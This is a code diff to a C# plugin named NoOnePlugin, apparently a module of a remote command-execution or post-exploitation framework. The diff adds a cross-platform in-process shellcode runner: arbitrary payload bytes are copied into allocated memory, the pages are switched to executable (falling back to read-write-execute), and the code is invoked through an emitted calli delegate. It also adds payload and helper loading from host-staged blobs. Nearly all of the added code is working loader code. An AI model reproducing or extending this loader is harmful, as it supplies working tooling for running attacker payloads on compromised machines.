@@ -4,6 +4,7 @@ using System.Diagnostics;
 using System.Globalization;
 using System.IO;
 using System.Reflection;
+using System.Reflection.Emit;
 using System.Runtime.InteropServices;
 using System.Security.Cryptography;
 using System.Text;
@@ -162,9 +163,46 @@ public sealed class NoOnePlugin
     [DllImport("libc", EntryPoint = "kill")]
     private static extern int PosixKill(int pid, int sig);
 
+    [DllImport("kernel32.dll", SetLastError = true)]
+    private static extern IntPtr VirtualAlloc(IntPtr lpAddress, UIntPtr dwSize, uint flAllocationType, uint flProtect);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    private static extern bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out uint lpflOldProtect);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    private static extern bool VirtualFree(IntPtr lpAddress, UIntPtr dwSize, uint dwFreeType);
+
+    [DllImport("kernel32.dll", SetLastError = true)]
+    private static extern bool FlushInstructionCache(IntPtr hProcess, IntPtr lpBaseAddress, UIntPtr dwSize);
+
+    [DllImport("kernel32.dll")]
+    private static extern IntPtr GetCurrentProcess();
+
+    [DllImport("libc", EntryPoint = "mmap", SetLastError = true)]
+    private static extern IntPtr PosixMmap(IntPtr addr, UIntPtr length, int prot, int flags, int fd, IntPtr offset);
+
+    [DllImport("libc", EntryPoint = "mprotect", SetLastError = true)]
+    private static extern int PosixMprotect(IntPtr addr, UIntPtr len, int prot);
+
+    [DllImport("libc", EntryPoint = "munmap", SetLastError = true)]
+    private static extern int PosixMunmap(IntPtr addr, UIntPtr length);
+
+    [DllImport("libc", EntryPoint = "getpagesize")]
+    private static extern int PosixGetPageSize();
+
+    [DllImport("libSystem.B.dylib", EntryPoint = "sys_icache_invalidate")]
+    private static extern void DarwinIcacheInvalidate(IntPtr start, UIntPtr len);
+
+    [DllImport("libgcc_s.so.1", EntryPoint = "__clear_cache")]
+    private static extern void GccClearCache(IntPtr beg, IntPtr end);
+
+    private delegate int ShellcodeCalliInvoker(IntPtr fnPtr, IntPtr argPtr, IntPtr argLen);
+
     private readonly object _sync = new object();
     private readonly List<HelperSlot> _slots = new List<HelperSlot>();
     private volatile object _hostRef;
+    private volatile Dictionary<string, object> _hostCtx;
+    private ShellcodeCalliInvoker _shellcodeInvoker;
     private string _stagedHelperPath;
     private string _stagedHelperSha;
 
@@ -188,11 +226,23 @@ public sealed class NoOnePlugin
         }
         if (cmd != "exec" || ctx.Length < 3) return false;
 
+        Dictionary<string, object> hostCtx = null;
+        if (ctx.Length >= 4 && ctx[3] is Dictionary<string, object>)
+        {
+            hostCtx = (Dictionary<string, object>)ctx[3];
+            _hostCtx = hostCtx;
+        }
+        else if (ctx.Length >= 5 && ctx[4] is Dictionary<string, object>)
+        {
+            hostCtx = (Dictionary<string, object>)ctx[4];
+            _hostCtx = hostCtx;
+        }
+
         Dictionary<string, object> objArgs = ctx[1] as Dictionary<string, object>;
         Dictionary<string, object> objOut = ctx[2] as Dictionary<string, object>;
         if (objArgs != null && objOut != null)
         {
-            RunExec(objArgs, objOut);
+            RunExec(objArgs, objOut, hostCtx);
             return true;
         }
         Dictionary<string, byte[]> binArgs = ctx[1] as Dictionary<string, byte[]>;
@@ -202,7 +252,7 @@ public sealed class NoOnePlugin
             Dictionary<string, object> tmpArgs = new Dictionary<string, object>();
             foreach (KeyValuePair<string, byte[]> kv in binArgs) tmpArgs[kv.Key] = kv.Value;
             Dictionary<string, object> tmpOut = new Dictionary<string, object>();
-            RunExec(tmpArgs, tmpOut);
+            RunExec(tmpArgs, tmpOut, hostCtx);
             foreach (KeyValuePair<string, object> kv in tmpOut)
             {
                 if (kv.Value is byte[]) binOut[kv.Key] = (byte[])kv.Value;
@@ -245,9 +295,12 @@ public sealed class NoOnePlugin
         }
     }
 
-    private void RunExec(Dictionary<string, object> args, Dictionary<string, object> output)
+    private void RunExec(Dictionary<string, object> args, Dictionary<string, object> output, Dictionary<string, object> hostCtx)
     {
         Stopwatch sw = Stopwatch.StartNew();
+        Dictionary<string, object> effHostCtx = hostCtx ?? _hostCtx;
+        string hostId = effHostCtx != null ? ArgString(effHostCtx, "host_id", "") : "";
+        if (hostId.Length > 0) output["host_id"] = hostId;
         try
         {
             string action = ArgString(args, "action", "native_status").Trim().ToLowerInvariant();
@@ -288,6 +341,7 @@ public sealed class NoOnePlugin
         }
         finally
         {
+            DotNetExecCommon.ReleaseOrphanBlobs(args, effHostCtx);
             if (!output.ContainsKey("duration_ms"))
             {
                 output["duration_ms"] = sw.ElapsedMilliseconds.ToString(CultureInfo.InvariantCulture);
@@ -338,6 +392,15 @@ public sealed class NoOnePlugin
             if (staging == null) return null;
 
             byte[] helperBytes = ArgBytes(args, "helper_bytes");
+            if (helperBytes == null || helperBytes.Length == 0)
+            {
+                string helperBlobId = ArgString(args, "helper_blob_id", "").Trim();
+                if (helperBlobId.Length > 0)
+                {
+                    helperBytes = TakeHostBlob(helperBlobId, MaxFilePayloadBytes, output);
+                    if (helperBytes == null) return null;
+                }
+            }
             string helperSha = ArgString(args, "helper_sha256", "").Trim().ToLowerInvariant();
             string actualSha = "";
             if (helperBytes != null && helperBytes.Length > 0)
@@ -388,12 +451,14 @@ public sealed class NoOnePlugin
 
             if (!Directory.Exists(staging) || !ProbeWritable(staging))
             {
-                SetErr(output, "staging_not_writable", "staging directory is not writable: " + staging);
+                output["reason_code"] = "staging_not_writable";
+                SetErr(output, "helper_staging_unavailable", "staging_not_writable: staging directory is not writable: " + staging);
                 return null;
             }
             if (IsLinuxNoExec(staging))
             {
-                SetErr(output, "staging_noexec", "staging directory is mounted noexec: " + staging);
+                output["reason_code"] = "staging_noexec";
+                SetErr(output, "helper_staging_unavailable", "staging_noexec: staging directory is mounted noexec: " + staging);
                 return null;
             }
 
@@ -418,7 +483,8 @@ public sealed class NoOnePlugin
             if (!isWin && !SetExecutableMode(binPath))
             {
                 DeleteDirectoryRecursive(dirPath);
-                SetErr(output, "staging_not_writable", "failed to mark helper executable: " + binPath);
+                output["reason_code"] = "staging_not_writable";
+                SetErr(output, "helper_staging_unavailable", "staging_not_writable: failed to mark helper executable: " + binPath);
                 return null;
             }
 
@@ -472,7 +538,7 @@ public sealed class NoOnePlugin
         output["staging_noexec"] = noExec ? "1" : "0";
         output["helper_staged"] = hasStaged ? "1" : "0";
 
-        if (IsTrue(ArgString(args, "verify_helper", "0")) || ArgBytes(args, "helper_bytes") != null)
+        if (IsTrue(ArgString(args, "verify_helper", "0")) || ArgBytes(args, "helper_bytes") != null || ArgString(args, "helper_blob_id", "").Trim().Length > 0)
         {
             string binPath = EnsureHelperStaged(args, output);
             if (binPath == null) return;
@@ -485,6 +551,20 @@ public sealed class NoOnePlugin
 
     private void HandleExecShellcode(Dictionary<string, object> args, Dictionary<string, object> output)
     {
+        string execMode = ArgString(args, "execution_mode", "helper").Trim().ToLowerInvariant();
+        if (execMode.Length == 0) execMode = "helper";
+        if (execMode != "helper" && execMode != "in_process")
+        {
+            SetErr(output, "invalid_argument", "execution_mode must be 'helper' or 'in_process'");
+            return;
+        }
+        bool confirmInProcess = IsTrue(ArgString(args, "confirm_in_process", "0"));
+        if (execMode == "in_process" && !confirmInProcess)
+        {
+            SetErr(output, "invalid_argument", "in_process execution_mode requires confirm_in_process=true");
+            return;
+        }
+
         string targetOs = NormalizeOs(DetectOsDescription());
         string targetArch = NormalizeArch(DetectProcessArch());
         string targetBits = DetectBits(targetArch);
@@ -507,14 +587,209 @@ public sealed class NoOnePlugin
 
         byte[] payload = ResolvePayload(args, output, MaxInlinePayloadBytes);
         if (payload == null) return;
-        string binPath = EnsureHelperStaged(args, output);
-        if (binPath == null) return;
         int entryOffset = ParseInt(ArgString(args, "entry_offset", "0"), 0);
         byte[] argBytes = ArgBytes(args, "arg_bytes") ?? Encoding.UTF8.GetBytes(ArgString(args, "arg_text", ""));
+
+        if (execMode == "in_process")
+        {
+            ExecuteShellcodeInProcess(targetOs, targetArch, entryOffset, payload, argBytes, output);
+            return;
+        }
+
+        string binPath = EnsureHelperStaged(args, output);
+        if (binPath == null) return;
         int timeoutMs = ParseTimeoutMs(ArgString(args, "timeout_ms", ""));
         RunHelperFrame(binPath, HlpModeShellcode, 0, entryOffset, payload, argBytes, timeoutMs, output);
         output["execution_mode"] = "helper";
         output["payload_bytes"] = payload.Length.ToString(CultureInfo.InvariantCulture);
+    }
+
+    private void ExecuteShellcodeInProcess(
+        string targetOs,
+        string targetArch,
+        int entryOffset,
+        byte[] payload,
+        byte[] argBytes,
+        Dictionary<string, object> output)
+    {
+        if (entryOffset < 0 || entryOffset >= payload.Length)
+        {
+            SetErr(output, "invalid_payload", "entry_offset out of bounds for payload length " + payload.Length.ToString(CultureInfo.InvariantCulture));
+            return;
+        }
+        ShellcodeCalliInvoker invoker = GetOrBuildShellcodeInvoker();
+        if (invoker == null)
+        {
+            SetErr(output, "dynamic_code_unsupported", "runtime does not support DynamicMethod/EmitCalli for in_process shellcode");
+            return;
+        }
+
+        bool isWin = targetOs == "windows";
+        bool isDarwin = targetOs == "darwin";
+        int pageSize = isWin ? 4096 : SafeGetPageSize();
+        long rawLen = payload.Length;
+        long rem = rawLen % pageSize;
+        long allocLen = rem == 0 ? rawLen : (rawLen + (pageSize - rem));
+        UIntPtr allocSize = new UIntPtr((ulong)allocLen);
+
+        IntPtr mem = IntPtr.Zero;
+        IntPtr argPtr = IntPtr.Zero;
+        bool isWinAlloc = false;
+        try
+        {
+            if (isWin)
+            {
+                mem = VirtualAlloc(IntPtr.Zero, allocSize, 0x3000u, 0x04u);
+                if (mem == IntPtr.Zero)
+                {
+                    SetErr(output, "mem_protect", "VirtualAlloc RW failed: " + Marshal.GetLastWin32Error().ToString(CultureInfo.InvariantCulture));
+                    return;
+                }
+                isWinAlloc = true;
+                Marshal.Copy(payload, 0, mem, payload.Length);
+                FlushInstructionCache(GetCurrentProcess(), mem, new UIntPtr((ulong)payload.Length));
+                uint oldProt;
+                if (!VirtualProtect(mem, allocSize, 0x20u, out oldProt))
+                {
+                    if (!VirtualProtect(mem, allocSize, 0x40u, out oldProt))
+                    {
+                        SetErr(output, "mem_protect", "VirtualProtect RX failed: " + Marshal.GetLastWin32Error().ToString(CultureInfo.InvariantCulture));
+                        return;
+                    }
+                }
+            }
+            else if (isDarwin)
+            {
+                // Strict W^X mmap(RW) -> mprotect(RX); never use MAP_JIT / pthread_jit_write_protect_np in-process.
+                mem = PosixMmap(IntPtr.Zero, allocSize, 3, 0x1002, -1, IntPtr.Zero);
+                if (mem == IntPtr.Zero || mem == new IntPtr(-1))
+                {
+                    int err = Marshal.GetLastWin32Error();
+                    SetErr(output, "mem_protect", "macOS mmap RW failed (errno=" + err.ToString(CultureInfo.InvariantCulture) + "); use isolated helper mode");
+                    return;
+                }
+                Marshal.Copy(payload, 0, mem, payload.Length);
+                try { DarwinIcacheInvalidate(mem, new UIntPtr((ulong)payload.Length)); } catch { }
+                if (PosixMprotect(mem, allocSize, 5) != 0)
+                {
+                    int err = Marshal.GetLastWin32Error();
+                    PosixMunmap(mem, allocSize);
+                    mem = IntPtr.Zero;
+                    SetErr(output, "mem_protect", "macOS mprotect RX disallowed (errno=" + err.ToString(CultureInfo.InvariantCulture) + "); use isolated helper mode");
+                    return;
+                }
+            }
+            else
+            {
+                // Linux/Unix: mmap(RW, MAP_PRIVATE|MAP_ANONYMOUS=0x22) -> icache flush -> mprotect(RX)
+                mem = PosixMmap(IntPtr.Zero, allocSize, 3, 0x22, -1, IntPtr.Zero);
+                if (mem == IntPtr.Zero || mem == new IntPtr(-1))
+                {
+                    int err = Marshal.GetLastWin32Error();
+                    SetErr(output, "mem_protect", "mmap RW failed (errno=" + err.ToString(CultureInfo.InvariantCulture) + ")");
+                    return;
+                }
+                Marshal.Copy(payload, 0, mem, payload.Length);
+                try { GccClearCache(mem, new IntPtr(mem.ToInt64() + payload.Length)); } catch { }
+                if (PosixMprotect(mem, allocSize, 5) != 0)
+                {
+                    if (PosixMprotect(mem, allocSize, 7) != 0)
+                    {
+                        int err = Marshal.GetLastWin32Error();
+                        SetErr(output, "mem_protect", "mprotect RX failed (errno=" + err.ToString(CultureInfo.InvariantCulture) + ")");
+                        return;
+                    }
+                }
+            }
+
+            if (argBytes != null && argBytes.Length > 0)
+            {
+                argPtr = Marshal.AllocHGlobal(argBytes.Length + 1);
+                Marshal.Copy(argBytes, 0, argPtr, argBytes.Length);
+                Marshal.WriteByte(argPtr, argBytes.Length, 0);
+            }
+            else
+            {
+                argPtr = Marshal.AllocHGlobal(1);
+                Marshal.WriteByte(argPtr, 0, 0);
+            }
+
+            IntPtr entryPtr = new IntPtr(mem.ToInt64() + entryOffset);
+            IntPtr argLenPtr = new IntPtr(argBytes != null ? argBytes.Length : 0);
+            int rc = invoker(entryPtr, argPtr, argLenPtr);
+
+            output["ok"] = "1";
+            output["execution_mode"] = "in_process";
+            output["exit_code"] = rc.ToString(CultureInfo.InvariantCulture);
+            output["payload_bytes"] = payload.Length.ToString(CultureInfo.InvariantCulture);
+            output["stdout"] = "";
+            output["stderr"] = "";
+            output["truncated"] = "0";
+            output["timed_out"] = "0";
+            output["crashed"] = "0";
+            output["output_bytes"] = "0";
+        }
+        finally
+        {
+            if (argPtr != IntPtr.Zero)
+            {
+                try { Marshal.FreeHGlobal(argPtr); } catch { }
+            }
+            if (mem != IntPtr.Zero && mem != new IntPtr(-1))
+            {
+                if (isWinAlloc)
+                {
+                    try { VirtualFree(mem, UIntPtr.Zero, 0x8000u); } catch { }
+                }
+                else
+                {
+                    try { PosixMunmap(mem, allocSize); } catch { }
+                }
+            }
+        }
+    }
+
+    private ShellcodeCalliInvoker GetOrBuildShellcodeInvoker()
+    {
+        lock (_sync)
+        {
+            if (_shellcodeInvoker != null) return _shellcodeInvoker;
+        }
+        try
+        {
+            DynamicMethod dm = new DynamicMethod(
+                "NoOneShellcodeCalli",
+                typeof(int),
+                new Type[] { typeof(IntPtr), typeof(IntPtr), typeof(IntPtr) },
+                typeof(NoOnePlugin).Module,
+                true);
+            ILGenerator il = dm.GetILGenerator();
+            il.Emit(OpCodes.Ldarg_1);
+            il.Emit(OpCodes.Ldarg_2);
+            il.Emit(OpCodes.Ldarg_0);
+            il.EmitCalli(OpCodes.Calli, CallingConvention.Cdecl, typeof(int), new Type[] { typeof(IntPtr), typeof(IntPtr) });
+            il.Emit(OpCodes.Ret);
+            ShellcodeCalliInvoker inv = (ShellcodeCalliInvoker)dm.CreateDelegate(typeof(ShellcodeCalliInvoker));
+            lock (_sync) { _shellcodeInvoker = inv; }
+            return inv;
+        }
+        catch
+        {
+            return null;
+        }
+    }
+
+    private static int SafeGetPageSize()
+    {
+        try
+        {
+            int ps = PosixGetPageSize();
+            return ps >= 4096 ? ps : 4096;
+        }
+        catch
+        {
+            return 4096;
+        }
     }
 
     private void HandleInspectPeFile(Dictionary<string, object> args, Dictionary<string, object> output)
@@ -671,6 +946,12 @@ public sealed class NoOnePlugin
             return inline;
         }
 
+        string payloadBlobId = ArgString(args, "payload_blob_id", "").Trim();
+        if (payloadBlobId.Length > 0)
+        {
+            return TakeHostBlob(payloadBlobId, MaxFilePayloadBytes, output);
+        }
+
         string path = ArgString(args, "payload_path", "").Trim();
         if (path.Length > 0)
         {
@@ -710,8 +991,40 @@ public sealed class NoOnePlugin
             return File.ReadAllBytes(path);
         }
 
-        SetErr(output, "invalid_argument", "payload bytes or payload_path required");
+        SetErr(output, "invalid_argument", "payload bytes, payload_blob_id, or payload_path required");
         return null;
+    }
+
+    private byte[] TakeHostBlob(string blobId, int maxBytes, Dictionary<string, object> output)
+    {
+        Dictionary<string, object> hostCtx = _hostCtx;
+        if (hostCtx == null)
+        {
+            SetErr(output, "connector_upgrade_required", "hostCtx is required for blob_id resolution");
+            return null;
+        }
+        object blobObj;
+        if (!hostCtx.TryGetValue("blob", out blobObj) || blobObj == null)
+        {
+            SetErr(output, "connector_upgrade_required", "hostCtx.blob bridge is unavailable");
+            return null;
+        }
+        object[] holder = new object[1];
+        bool ok = false;
+        try { ok = blobObj.Equals(new object[] { "take", blobId, holder }); }
+        catch { ok = false; }
+        if (!ok || !(holder[0] is byte[]))
+        {
+            SetErr(output, "blob_not_found", "staged blob not found or not ready: " + blobId);
+            return null;
+        }
+        byte[] data = (byte[])holder[0];
+        if (data.Length == 0 || data.Length > maxBytes)
+        {
+            SetErr(output, "payload_too_large", "blob payload size out of bounds (1.." + maxBytes.ToString(CultureInfo.InvariantCulture) + ")");
+            return null;
+        }
+        return data;
     }
 
     private static void RunHelperFrame(
@@ -833,7 +1146,7 @@ public sealed class NoOnePlugin
 
             if (timedOut)
             {
-                SetErr(output, "execution_timeout", "isolated helper timed out after " + timeoutMs + " ms and was terminated");
+                SetErr(output, "timeout", "isolated helper timed out after " + timeoutMs + " ms and was terminated");
                 return;
             }
 
@@ -1091,243 +1404,37 @@ public sealed class NoOnePlugin
 
     private static bool HasAllowedRoots(string allowedRootsRaw)
     {
-        return SplitAllowedRoots(allowedRootsRaw).Count > 0;
+        return DotNetExecCommon.HasAllowedRoots(allowedRootsRaw);
     }
 
     private static bool HasControlChar(string s)
     {
-        if (s == null) return false;
-        for (int i = 0; i < s.Length; i++)
-        {
-            char c = s[i];
-            if (c <= 0x1F || c == 0x7F) return true;
-        }
-        return false;
+        return DotNetExecCommon.HasControlChar(s);
     }
 
     private static bool IsExplicitAbsolutePath(string p)
     {
-        if (string.IsNullOrEmpty(p)) return false;
-        string s = p.Trim();
-        if (s.Length == 0) return false;
-        if (s.StartsWith("/", StringComparison.Ordinal) || s.StartsWith("\\\\", StringComparison.Ordinal)) return true;
-        if (s.Length >= 3 && char.IsLetter(s[0]) && s[1] == ':' && (s[2] == '\\' || s[2] == '/')) return true;
-        return false;
+        return DotNetExecCommon.IsExplicitAbsolutePath(p);
     }
 
     private static string CanonicalizePath(string rawPath)
     {
-        if (string.IsNullOrEmpty(rawPath)) return null;
-        string trimmed = rawPath.Trim();
-        if (trimmed.Length == 0 || HasControlChar(trimmed)) return null;
-
-        string full;
-        try { full = Path.GetFullPath(trimmed); }
-        catch { return null; }
-
-        string direct = TryCanonicalizeExisting(full);
-        if (direct != null) return TrimTrailingPathSep(direct);
-        if (IsDanglingReparseOrSymlink(full)) return null;
-
-        List<string> tail = new List<string>();
-        string cur = full;
-        while (true)
-        {
-            string name = Path.GetFileName(cur);
-            string parent = Path.GetDirectoryName(cur);
-            if (string.IsNullOrEmpty(parent) || parent == cur)
-            {
-                return TrimTrailingPathSep(full);
-            }
-            if (!string.IsNullOrEmpty(name)) tail.Insert(0, name);
-            cur = parent;
-            string ancReal = TryCanonicalizeExisting(cur);
-            if (ancReal != null)
-            {
-                string rebuilt = ancReal;
-                for (int i = 0; i < tail.Count; i++) rebuilt = Path.Combine(rebuilt, tail[i]);
-                try { return TrimTrailingPathSep(Path.GetFullPath(rebuilt)); }
-                catch { return null; }
-            }
-            if (IsDanglingReparseOrSymlink(cur)) return null;
-        }
-    }
-
-    private static string TryCanonicalizeExisting(string fullPath)
-    {
-        if (!File.Exists(fullPath) && !Directory.Exists(fullPath)) return null;
-#if NET8_MODERN
-        return ResolveModernPathWithAncestors(fullPath);
-#else
-        if (Path.DirectorySeparatorChar == '\\') return TryWin32FinalPath(fullPath);
-        return TryPosixRealPath(fullPath);
-#endif
-    }
-
-#if NET8_MODERN
-    private static string ResolveModernPathWithAncestors(string fullPath)
-    {
-        try
-        {
-            string root = Path.GetPathRoot(fullPath);
-            if (string.IsNullOrEmpty(root)) return null;
-            string rel = fullPath.Substring(root.Length);
-            string[] segs = rel.Split(new char[] { Path.DirectorySeparatorChar, Path.AltDirectorySeparatorChar }, StringSplitOptions.RemoveEmptyEntries);
-            string cur = root;
-            cur = ResolveSingleModernTarget(cur) ?? cur;
-            for (int i = 0; i < segs.Length; i++)
-            {
-                string next = Path.Combine(cur, segs[i]);
-                if (!File.Exists(next) && !Directory.Exists(next)) return null;
-                cur = ResolveSingleModernTarget(next) ?? next;
-            }
-            return Path.GetFullPath(cur);
-        }
-        catch
-        {
-            return null;
-        }
-    }
-
-    private static string ResolveSingleModernTarget(string path)
-    {
-        try
-        {
-            FileSystemInfo info = Directory.Exists(path) ? (FileSystemInfo)new DirectoryInfo(path) : new FileInfo(path);
-            FileSystemInfo resolved = info.ResolveLinkTarget(true);
-            return resolved != null ? Path.GetFullPath(resolved.FullName) : null;
-        }
-        catch
-        {
-            return null;
-        }
-    }
-#else
-    private static string TryWin32FinalPath(string path)
-    {
-        IntPtr handle = CreateFileW(path, 0u, FileShareAll, IntPtr.Zero, OpenExisting, FileFlagBackupSemantics, IntPtr.Zero);
-        if (handle == IntPtr.Zero || handle == new IntPtr(-1)) return null;
-        try
-        {
-            StringBuilder sb = new StringBuilder(1024);
-            uint n = GetFinalPathNameByHandleW(handle, sb, (uint)sb.Capacity, 0u);
-            if (n == 0u) return null;
-            if (n >= sb.Capacity)
-            {
-                sb = new StringBuilder((int)n + 1);
-                n = GetFinalPathNameByHandleW(handle, sb, (uint)sb.Capacity, 0u);
-                if (n == 0u) return null;
-            }
-            string finalPath = sb.ToString();
-            if (finalPath.StartsWith("\\\\?\\UNC\\", StringComparison.OrdinalIgnoreCase))
-            {
-                return "\\\\" + finalPath.Substring(8);
-            }
-            if (finalPath.StartsWith("\\\\?\\", StringComparison.OrdinalIgnoreCase))
-            {
-                return finalPath.Substring(4);
-            }
-            return finalPath;
-        }
-        finally
-        {
-            CloseHandle(handle);
-        }
-    }
-
-    private static string TryPosixRealPath(string path)
-    {
-        IntPtr buf = Marshal.AllocHGlobal(8192);
-        try
-        {
-            IntPtr res = PosixRealPath(path, buf);
-            if (res == IntPtr.Zero) return null;
-            return Marshal.PtrToStringAnsi(res);
-        }
-        finally
-        {
-            Marshal.FreeHGlobal(buf);
-        }
-    }
-#endif
-
-    private static bool IsDanglingReparseOrSymlink(string path)
-    {
-        try
-        {
-#if NET8_MODERN
-            FileSystemInfo info = Directory.Exists(path) ? (FileSystemInfo)new DirectoryInfo(path) : new FileInfo(path);
-            if (!string.IsNullOrEmpty(info.LinkTarget))
-            {
-                return !File.Exists(path) && !Directory.Exists(path);
-            }
-            return false;
-#else
-            if (Path.DirectorySeparatorChar == '\\')
-            {
-                uint attrs = GetFileAttributesW(path);
-                if (attrs != InvalidFileAttributes && (attrs & FileAttributeReparsePoint) != 0)
-                {
-                    return TryWin32FinalPath(path) == null;
-                }
-                return false;
-            }
-            IntPtr buf = Marshal.AllocHGlobal(4096);
-            try
-            {
-                long n = PosixReadLink(path, buf, new IntPtr(4096)).ToInt64();
-                return n >= 0 && TryPosixRealPath(path) == null;
-            }
-            finally
-            {
-                Marshal.FreeHGlobal(buf);
-            }
-#endif
-        }
-        catch
-        {
-            return false;
-        }
+        return DotNetExecCommon.CanonicalizePath(rawPath);
     }
 
     private static string TrimTrailingPathSep(string p)
     {
-        if (string.IsNullOrEmpty(p)) return p;
-        while (p.Length > 1 && (p.EndsWith("/", StringComparison.Ordinal) || p.EndsWith("\\", StringComparison.Ordinal)))
-        {
-            if (p.Length == 3 && char.IsLetter(p[0]) && p[1] == ':') break;
-            if (p.Length == 2 && p[0] == '\\' && p[1] == '\\') break;
-            p = p.Substring(0, p.Length - 1);
-        }
-        return p;
+        return DotNetExecCommon.TrimTrailingPathSep(p);
     }
 
     private static bool PathWithinRoot(string canonTarget, string canonRoot)
     {
-        if (string.IsNullOrEmpty(canonTarget) || string.IsNullOrEmpty(canonRoot)) return false;
-        string t = TrimTrailingPathSep(canonTarget);
-        string r = TrimTrailingPathSep(canonRoot);
-        StringComparison cmp = Path.DirectorySeparatorChar == '\\' ? StringComparison.OrdinalIgnoreCase : StringComparison.Ordinal;
-        if (string.Equals(t, r, cmp)) return true;
-        string prefix = (r.EndsWith("/", StringComparison.Ordinal) || r.EndsWith("\\", StringComparison.Ordinal))
-            ? r : (r + Path.DirectorySeparatorChar);
-        return t.StartsWith(prefix, cmp);
+        return DotNetExecCommon.PathWithinRoot(canonTarget, canonRoot);
     }
 
     private static string CanonicalizeWithinAllowedRoots(string rawPath, string allowedRootsRaw)
     {
-        if (string.IsNullOrEmpty(rawPath)) return null;
-        if (HasAllowedRoots(allowedRootsRaw) && !IsExplicitAbsolutePath(rawPath)) return null;
-        string canonTarget = CanonicalizePath(rawPath);
-        if (canonTarget == null) return null;
-        List<string> roots = SplitAllowedRoots(allowedRootsRaw);
-        if (roots.Count == 0) return canonTarget;
-        for (int i = 0; i < roots.Count; i++)
-        {
-            string canonRoot = CanonicalizePath(roots[i]);
-            if (canonRoot != null && PathWithinRoot(canonTarget, canonRoot)) return canonTarget;
-        }
-        return null;
+        return DotNetExecCommon.CanonicalizeWithinAllowedRoots(rawPath, allowedRootsRaw);
     }
 
     // ==================== Platform & Mount Utilities ====================
@@ -1511,7 +1618,7 @@ public sealed class NoOnePlugin
                     }
                     if (mp == null || opts == null) continue;
                     bool match = mp == "/" ? target.StartsWith("/", StringComparison.Ordinal) : (target == mp || target.StartsWith(mp + "/", StringComparison.Ordinal));
-                    if (match && mp.Length > bestLen)
+                    if (match && mp.Length >= bestLen)
                     {
                         bestLen = mp.Length;
                         bestNoExec = HasNoExecOption(opts);
@@ -1587,18 +1694,7 @@ public sealed class NoOnePlugin
 
     private static string RandomHex(int byteLen)
     {
-        byte[] b = new byte[byteLen];
-        RandomNumberGenerator rng = RandomNumberGenerator.Create();
-        try
-        {
-            rng.GetBytes(b);
-        }
-        finally
-        {
-            IDisposable disp = rng as IDisposable;
-            if (disp != null) disp.Dispose();
-        }
-        return HexEncode(b);
+        return DotNetExecCommon.RandomHex(byteLen);
     }
 
     private static string HexEncode(byte[] b)
